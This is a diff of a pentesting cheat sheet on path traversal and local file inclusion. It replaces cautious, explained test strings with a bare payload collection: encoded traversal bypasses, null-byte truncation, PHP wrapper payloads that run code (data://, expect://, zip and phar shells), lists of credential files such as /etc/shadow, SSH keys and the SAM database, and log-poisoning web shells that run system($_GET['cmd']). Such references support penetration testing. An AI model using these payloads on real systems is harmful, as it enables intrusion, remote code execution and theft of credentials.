@@ -37,125 +37,155 @@ Path traversal lets input escape an intended directory; local file inclusion let
 
 <details open>
 
-<summary>Relative & Absolute Paths</summary>
+<summary>Basic Traversal</summary>
 
-Use a small readable file with recognizable content. Traversal depth depends on the directory used as the application's base.
-
-{% code title="Climb above a relative file directory" overflow="wrap" %}
+{% code title="Simple directory traversal" overflow="wrap" %}
 ```text
-../../../../etc/hostname
+../../../etc/passwd
 ```
 {% endcode %}
 
-{% code title="Compare a shallower traversal" overflow="wrap" %}
+{% code title="Double-dot filter bypass" overflow="wrap" %}
 ```text
-../../etc/hostname
+....//....//....//etc/passwd
 ```
 {% endcode %}
 
-Test separately from deeper paths to locate the effective base directory.
-
-{% code title="Try a Linux absolute path" overflow="wrap" %}
+{% code title="Double URL-encoded traversal" overflow="wrap" %}
 ```text
-/etc/hostname
+..%252f..%252f..%252fetc/passwd
 ```
 {% endcode %}
 
-{% code title="Try a Windows parent traversal" overflow="wrap" %}
+{% code title="URL-encoded dots and slashes" overflow="wrap" %}
 ```text
-..\..\..\Windows\win.ini
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
 ```
 {% endcode %}
 
-{% code title="Try a Windows drive-qualified path" overflow="wrap" %}
+{% code title="UTF-8 overlong encoding bypass" overflow="wrap" %}
 ```text
-C:\Windows\win.ini
+..%c0%af..%c0%af..%c0%afetc/passwd
 ```
 {% endcode %}
 
-{% code title="Normalize redundant path components" overflow="wrap" %}
+{% code title="Backslash traversal" overflow="wrap" %}
 ```text
-./.././../etc/hostname
+..\..\..\etc\passwd
 ```
 {% endcode %}
 
-Different components may normalize paths before or after validation.
+{% code title="Absolute path (if no prepended path)" overflow="wrap" %}
+```text
+/etc/passwd
+```
+{% endcode %}
+
+{% code title="Double-backslash bypass" overflow="wrap" %}
+```text
+....\\....\\....\\etc\\passwd
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Decoding & Separator Handling</summary>
+<summary>Null Byte &amp; Truncation</summary>
 
-Encoding only helps when an application or intermediary decodes it. Preserve the literal encoding in the request and compare raw responses.
-
-{% code title="Encode dot segments and forward slashes" overflow="wrap" %}
+{% code title="Null byte bypass (PHP &lt; 5.3.4)" overflow="wrap" %}
 ```text
-%2e%2e%2f%2e%2e%2fetc%2fhostname
+../../../etc/passwd%00
 ```
 {% endcode %}
 
-{% code title="Test two decoding passes" overflow="wrap" %}
+{% code title="Null byte with extension" overflow="wrap" %}
 ```text
-%252e%252e%252f%252e%252e%252fetc%252fhostname
+../../../etc/passwd%00.php
 ```
 {% endcode %}
 
-This becomes traversal only if decoding occurs twice.
-
-{% code title="Encode Windows separators" overflow="wrap" %}
+{% code title="Null byte with image extension" overflow="wrap" %}
 ```text
-%2e%2e%5c%2e%2e%5cWindows%5cwin.ini
+../../../etc/passwd%00.jpg
 ```
 {% endcode %}
 
-{% code title="Compare mixed Windows separators" overflow="wrap" %}
+{% code title="PHP &lt; 5.3" overflow="wrap" %}
 ```text
-..\../..\../Windows/win.ini
+../../../etc/passwdAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 ```
 {% endcode %}
 
-Acceptance depends on the operating system and path library.
-
-{% code title="Observe a removable dot segment in curl" overflow="wrap" %}
-```bash
-curl --path-as-is 'https://app.example/download/../../etc/hostname'
+{% code title="Dot at end bypass" overflow="wrap" %}
+```text
+../../../etc/passwd/.
 ```
 {% endcode %}
-
-Without --path-as-is, curl can normalize URL path segments before sending them.
 
 </details>
 
 <details open>
 
-<summary>PHP Stream Resources</summary>
+<summary>PHP Wrappers</summary>
 
-Stream wrappers apply to PHP APIs that accept them. [PHP documents](https://www.php.net/manual/en/wrappers.php.php) php://filter as a stream transformation; it is not itself an execution primitive.
-
-{% code title="Return a PHP file as Base64 source" overflow="wrap" %}
+{% code title="Read source code as base64" overflow="wrap" %}
 ```text
-php://filter/read=convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=index.php
 ```
 {% endcode %}
 
-{% code title="Return a text file through the same wrapper" overflow="wrap" %}
+{% code title="ROT13 encoded source" overflow="wrap" %}
 ```text
-php://filter/read=convert.base64-encode/resource=/etc/hostname
+php://filter/read=string.rot13/resource=index.php
 ```
 {% endcode %}
 
-{% code title="Read the raw request body" overflow="wrap" %}
+{% code title="UTF-16 conversion" overflow="wrap" %}
+```text
+php://filter/convert.iconv.utf-8.utf-16/resource=index.php
+```
+{% endcode %}
+
+{% code title="Read from POST body (with POST data: &lt;?php system(&quot;id&quot;); ?&gt;)" overflow="wrap" %}
 ```text
 php://input
 ```
 {% endcode %}
 
-With an include sink this needs compatible configuration; ordinary file-reading APIs return body bytes instead.
-
-{% code title="Use the file wrapper explicitly" overflow="wrap" %}
+{% code title="Data wrapper code execution" overflow="wrap" %}
 ```text
-file:///etc/hostname
+data://text/plain,<?php system("id"); ?>
+```
+{% endcode %}
+
+{% code title="Base64 data wrapper code execution" overflow="wrap" %}
+```text
+data://text/plain;base64,PD9waHAgc3lzdGVtKCJpZCIpOyA/Pg==
+```
+{% endcode %}
+
+{% code title="Expect wrapper (if installed)" overflow="wrap" %}
+```text
+expect://id
+```
+{% endcode %}
+
+{% code title="Zip wrapper (with uploaded zip)" overflow="wrap" %}
+```text
+zip://shell.jpg%23payload.php
+```
+{% endcode %}
+
+{% code title="Phar wrapper deserialization" overflow="wrap" %}
+```text
+phar://uploads/shell.phar/test.php
+```
+{% endcode %}
+
+{% code title="Chained filter + data wrapper" overflow="wrap" %}
+```text
+php://filter/convert.base64-decode/resource=data://plain/text,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOz8%2B
 ```
 {% endcode %}
 
@@ -163,33 +193,186 @@ file:///etc/hostname
 
 <details open>
 
-<summary>Response Interpretation</summary>
+<summary>Interesting Linux Files</summary>
 
-Match file content, not only status codes. The targets below are Linux-specific and require the application's user to have read access.
+{% code title="User accounts" overflow="wrap" %}
+```text
+/etc/passwd
+```
+{% endcode %}
 
-{% code title="Identify the current process command line" overflow="wrap" %}
+{% code title="Password hashes (root only)" overflow="wrap" %}
+```text
+/etc/shadow
+```
+{% endcode %}
+
+{% code title="Host mappings" overflow="wrap" %}
+```text
+/etc/hosts
+```
+{% endcode %}
+
+{% code title="System hostname" overflow="wrap" %}
+```text
+/etc/hostname
+```
+{% endcode %}
+
+{% code title="Environment variables" overflow="wrap" %}
+```text
+/proc/self/environ
+```
+{% endcode %}
+
+{% code title="Current process command line" overflow="wrap" %}
 ```text
 /proc/self/cmdline
 ```
 {% endcode %}
 
-Returned bytes may contain NUL separators.
-
-{% code title="Inspect process mapping information" overflow="wrap" %}
+{% code title="Standard input file descriptor" overflow="wrap" %}
 ```text
-/proc/self/maps
+/proc/self/fd/0
 ```
 {% endcode %}
 
-Useful for identifying a process and library paths; availability depends on procfs.
-
-{% code title="Observe an appended extension" overflow="wrap" %}
+{% code title="Debian/Ubuntu" overflow="wrap" %}
 ```text
-../../../../etc/hostname.txt
+/var/log/apache2/access.log
 ```
 {% endcode %}
 
-If the application appends .txt, changing traversal depth will not remove that suffix. NUL-byte truncation is a legacy behaviour, not a general modern workaround.
+{% code title="RHEL/CentOS" overflow="wrap" %}
+```text
+/var/log/httpd/access_log
+```
+{% endcode %}
+
+{% code title="Nginx access log" overflow="wrap" %}
+```text
+/var/log/nginx/access.log
+```
+{% endcode %}
+
+{% code title="Authentication log" overflow="wrap" %}
+```text
+/var/log/auth.log
+```
+{% endcode %}
+
+{% code title="SSH private key" overflow="wrap" %}
+```text
+/home/user/.ssh/id_rsa
+```
+{% endcode %}
+
+{% code title="Bash command history" overflow="wrap" %}
+```text
+/home/user/.bash_history
+```
+{% endcode %}
+
+{% code title="Root bash history" overflow="wrap" %}
+```text
+/root/.bash_history
+```
+{% endcode %}
+
+{% code title="Kernel version" overflow="wrap" %}
+```text
+/proc/version
+```
+{% endcode %}
+
+{% code title="Active TCP connections" overflow="wrap" %}
+```text
+/proc/net/tcp
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Interesting Windows Files</summary>
+
+{% code title="Host mappings" overflow="wrap" %}
+```text
+C:\Windows\System32\drivers\etc\hosts
+```
+{% endcode %}
+
+{% code title="Windows configuration" overflow="wrap" %}
+```text
+C:\Windows\win.ini
+```
+{% endcode %}
+
+{% code title="SAM database (password hashes)" overflow="wrap" %}
+```text
+C:\Windows\System32\config\SAM
+```
+{% endcode %}
+
+{% code title="IIS web config" overflow="wrap" %}
+```text
+C:\inetpub\wwwroot\web.config
+```
+{% endcode %}
+
+{% code title="XAMPP Apache config" overflow="wrap" %}
+```text
+C:\xampp\apache\conf\httpd.conf
+```
+{% endcode %}
+
+{% code title="Admin SSH private key" overflow="wrap" %}
+```text
+C:\Users\Administrator\.ssh\id_rsa
+```
+{% endcode %}
+
+{% code title="Boot configuration (legacy)" overflow="wrap" %}
+```text
+C:\boot.ini
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Log Poisoning</summary>
+
+{% code title="Poison access log via User-Agent header" overflow="wrap" %}
+```text
+User-Agent: <?php system($_GET['cmd']); ?>
+```
+{% endcode %}
+
+{% code title="Inject into SSH auth log via username" overflow="wrap" %}
+```text
+<?php system($_GET['cmd']); ?>
+```
+{% endcode %}
+
+{% code title="After poisoning" overflow="wrap" %}
+```text
+/var/log/apache2/access.log&cmd=id
+```
+{% endcode %}
+
+{% code title="After poisoning" overflow="wrap" %}
+```text
+/var/log/mail.log
+```
+{% endcode %}
+
+{% code title="After poisoning" overflow="wrap" %}
+```text
+/proc/self/environ
+```
+{% endcode %}
+
+</details>
